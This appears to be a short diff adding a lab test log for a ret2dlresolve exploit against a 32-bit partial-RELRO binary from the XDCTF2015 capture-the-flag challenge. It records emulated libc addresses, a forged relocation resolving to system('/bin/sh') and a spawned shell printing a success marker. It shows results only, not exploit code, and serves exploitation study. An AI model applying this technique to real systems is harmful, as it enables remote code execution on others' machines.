@@ -1,0 +1,18 @@
+
+==============================================================================
+== ret2dlresolve
+==============================================================================
+
+binary    : C:\lab2a\bin\advanced\main_partial_relro_32
+rootfs    : C:\lab2a\env\rootfs1604
+events    : [('system', '/bin/sh', 2146684340, 134524452)]
+checks    :
+  libc base (emulated) = 0x90003000
+  system@libc = 0x9003dda0
+  forged relocation resolved by ld.so and system('/bin/sh') called: True
+  marker in output: True
+
+Welcome to XDCTF2015~!
+/bin/sh: 0: can't access tty; job control turned off
+$ PWNED_ret2dlresolve
+
